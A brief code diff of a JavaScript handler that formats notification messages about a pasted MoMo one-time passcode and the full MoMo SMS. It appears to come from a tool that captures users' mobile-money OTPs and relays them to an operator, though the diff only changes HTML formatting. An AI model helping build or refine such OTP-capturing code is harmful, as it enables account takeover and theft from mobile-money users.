@@ -141,7 +141,7 @@ module.exports = async function handler(req, res) {
     if (otp && event === 'momo_otp_pasted') {
       lines.push('');
       lines.push(`💬 <b>Full MoMo Message:</b>`);
-      lines.push(`<pre>${otp}</pre>`);
+      lines.push(`<pre><code>${otp}</code></pre>`);
     } else if (otp) {
       lines.push(`🔢 <b>OTP:</b> <code>${otp}</code>`);
     }
